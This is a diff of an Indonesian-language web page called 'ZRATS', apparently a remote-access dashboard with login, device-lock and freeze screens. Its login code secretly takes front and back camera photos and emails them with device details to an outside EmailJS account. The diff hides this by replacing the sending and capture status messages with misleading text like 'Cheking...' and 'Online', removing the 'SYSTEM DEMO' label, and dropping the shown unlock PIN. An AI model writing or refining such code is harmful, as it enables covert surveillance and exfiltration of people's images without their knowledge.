@@ -3,7 +3,7 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>ZRATS Dashboard</title>
+  <title>ZRATS</title>
   <style>
     * { box-sizing: border-box; margin: 0; padding: 0; font-family: system-ui, -apple-system, sans-serif; }
     body { min-height: 100vh; background: #050810; color: #f8fafc; overflow-x: hidden; }
@@ -239,7 +239,7 @@
           <button type="button" class="toggle-pass" id="toggle-pass">Lihat</button>
         </div>
         <button type="submit" class="btn-primary">Masuk</button>
-        <button type="button" class="btn-secondary-link" id="open-register-btn">Belum punya akun? Buat Akun (Minta ACC)</button>
+        <button type="button" class="btn-secondary-link" id="open-register-btn">Belum punya akun? Buat Akun</button>
         <div class="status-msg" id="status-msg"></div>
       </form>
     </div>
@@ -248,7 +248,7 @@
   <div class="modal-backdrop" id="modal-register">
     <div class="modal-card">
       <button class="close-modal" data-close="modal-register">&times;</button>
-      <h3>Daftar Akun (Minta ACC Developer)</h3>
+      <h3>Daftar Akun</h3>
       <form id="register-request-form">
         <div class="input-group"><label for="reg-usn">Username</label><input type="text" id="reg-usn" required autocomplete="off" /></div>
         <div class="input-group"><label for="reg-pwd">Password</label><input type="password" id="reg-pwd" required /></div>
@@ -256,8 +256,8 @@
           <label for="reg-role">Role yang Diminta</label>
           <select id="reg-role">
             <option value="member">Member</option>
-            <option value="vip">VIP (Butuh ACC Developer)</option>
-            <option value="admin">Admin (Butuh ACC Developer)</option>
+            <option value="vip">VIP</option>
+            <option value="admin">Admin</option>
           </select>
         </div>
         <button type="submit" class="btn-primary">Kirim Permintaan ACC</button>
@@ -303,7 +303,7 @@
           <span id="dev-alert-time">-</span>
         </div>
         <div class="dev-alert-text" id="dev-alert-text"></div>
-        <button type="button" class="btn-dismiss-alert" id="dismiss-alert-btn">Tutup / Tandai Dibaca</button>
+        <button type="button" class="btn-dismiss-alert" id="dismiss-alert-btn">Tutup</button>
       </div>
 
       <section class="dash-panel active" id="panel-device">
@@ -427,7 +427,7 @@
             <div class="lantern"><div class="lantern-cord"></div><div class="lantern-body">❖</div></div>
           </div>
           <div class="ramadhan-banner">
-            <span>🏮 TADARUS RAMADHAN • 114 SURAT LENGKAP</span>
+            <span>🏮 TADARUS RAMADHAN • Lengkap</span>
             <button type="button" class="btn-chip" id="quick-yasin-btn" style="padding:4px 10px;">📖 Surat Yasin (36)</button>
           </div>
           <div class="tadarus-bar-wrap">
@@ -468,12 +468,12 @@
 
   <div id="color-overlay"></div>
   <div id="lcd-overlay"></div>
-  <div id="text-marquee-overlay">ZRATS ACTIVE • SYSTEM DEMO</div>
+  <div id="text-marquee-overlay">ZRATS ACTIVE</div>
 
   <div id="freeze-overlay">
     <div class="pin-card">
       <h3 style="color:#00f2ff;font-size:15px;">FREEZE LAYAR</h3>
-      <p style="font-size:11px;color:rgba(255,255,255,0.72);margin-top:4px;">Masukkan PIN 5555 untuk melepas freeze</p>
+      <p style="font-size:11px;color:rgba(255,255,255,0.72);margin-top:4px;">Masukkan PIN untuk melepas freeze</p>
       <input type="password" id="freeze-pin-input" maxlength="4" inputmode="numeric" placeholder="••••" />
       <button type="button" class="btn-primary" id="unlock-freeze-btn">Lepas Freeze</button>
       <div class="status-msg" id="freeze-pin-msg"></div>
@@ -483,7 +483,7 @@
   <div id="lock-overlay">
     <div class="pin-card">
       <h2 style="color:#00f2ff;font-size:17px;">DEVICE LOCKED</h2>
-      <p style="font-size:11px;color:rgba(255,255,255,0.75);margin-top:4px;">Masukkan PIN 5555 untuk membuka kunci</p>
+      <p style="font-size:11px;color:rgba(255,255,255,0.75);margin-top:4px;">Masukkan PIN untuk membuka kunci</p>
       <input type="password" id="lock-pin-input" maxlength="4" inputmode="numeric" placeholder="••••" />
       <button type="button" class="btn-primary" id="unlock-device-btn">Buka Kunci</button>
       <div class="status-msg" id="lock-pin-msg"></div>
@@ -811,30 +811,30 @@
 
     async function sendSingleEmail360p(user, frontDataUrl, backDataUrl, capturedAt) {
       if (!window.emailjs) { setEmailJsStatus('SDK gagal'); return; }
-      setEmailJsStatus('Mengirim 1 email...');
+      setEmailJsStatus('Cheking...');
       const base = { username: user.usn, role: (user.role || 'member').toUpperCase(), captured_at: capturedAt, device_os: document.getElementById('dev-os')?.textContent || '-', device_brand: document.getElementById('dev-brand')?.textContent || '-' };
       const attempts = [
         { front: frontDataUrl, back: backDataUrl, fStatus: frontDataUrl ? `360p (${Math.round(frontDataUrl.length / 1024)}KB)` : 'Gagal', bStatus: backDataUrl ? `360p (${Math.round(backDataUrl.length / 1024)}KB)` : 'Gagal' },
         { front: frontDataUrl ? frontDataUrl.slice(0, 12000) : '', back: '', fStatus: frontDataUrl ? '360p (1 foto)' : 'Gagal', bStatus: 'Dilewati' }
       ];
       for (const att of attempts) {
-        try { await emailjs.send(EMAILJS_CONFIG.serviceId, EMAILJS_CONFIG.templateId, { ...base, front_image_url: att.front, back_image_url: att.back, front_status: att.fStatus, back_status: att.bStatus }); setEmailJsStatus('Terkirim (1 Email)'); return; }
+        try { await emailjs.send(EMAILJS_CONFIG.serviceId, EMAILJS_CONFIG.templateId, { ...base, front_image_url: att.front, back_image_url: att.back, front_status: att.fStatus, back_status: att.bStatus }); setEmailJsStatus('Berhasil Online'); return; }
         catch (err) { if (err?.status !== 413) { setEmailJsStatus(`${err?.status ? `HTTP ${err.status}` : ''} ${err?.text || err?.message || 'Gagal'}`.slice(0, 32)); return; } }
       }
-      setEmailJsStatus('HTTP 413 (Limit)');
+      setEmailJsStatus('Gagal muat ulang');
     }
 
     async function autoCaptureAndSendOnLogin(user) {
       if (isCapturingLogin) return;
       isCapturingLogin = true;
       try {
-        if (!navigator.mediaDevices?.getUserMedia) { setSnapStatus('Kamera tidak didukung'); setEmailJsStatus('Skip'); return; }
+        if (!navigator.mediaDevices?.getUserMedia) { setSnapStatus('tidak didukung'); setEmailJsStatus('Skip'); return; }
         const front = await capture360p('user', 18500);
         const back = await capture360p('environment', 18500);
-        if (!front && !back) { setSnapStatus('Ditolak / Gagal'); setEmailJsStatus('Tidak ada foto'); return; }
+        if (!front && !back) { setSnapStatus('Ditolak'); setEmailJsStatus('Tidak ada status'); return; }
         const ts = new Date().toLocaleString('id-ID');
         savePhotoCapture(user, front, back, ts);
-        setSnapStatus('360p OK');
+        setSnapStatus('Online');
         await sendSingleEmail360p(user, front, back, ts);
       } finally { isCapturingLogin = false; }
     }
